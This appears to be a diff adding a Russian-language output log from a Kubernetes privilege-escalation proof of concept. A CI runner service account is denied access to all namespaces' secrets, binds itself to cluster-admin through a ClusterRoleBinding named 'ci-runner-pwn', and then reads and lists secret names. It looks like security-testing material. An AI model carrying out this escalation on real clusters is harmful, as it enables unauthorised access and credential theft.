@@ -1,0 +1,16 @@
+== 1. До эскалации: читаем секреты всех неймспейсов
+HTTP 403
+== 2. Создаём ClusterRoleBinding на cluster-admin для самих себя
+  "kind": "ClusterRoleBinding",
+    "name": "ci-runner-pwn",
+      "kind": "ServiceAccount",
+      "name": "ci-runner",
+    "kind": "ClusterRole",
+    "name": "cluster-admin"
+== 3. После эскалации: читаем секреты всех неймспейсов
+HTTP 200
+секреты всех неймспейсов (первые имена):
+        "name": "sh.helm.release.v1.falco.v1",
+          "name": "falco",
+        "name": "bootstrap-token-abcdef",
+        "name": "kyverno-svc.kyverno.svc.kyverno-tls-ca",
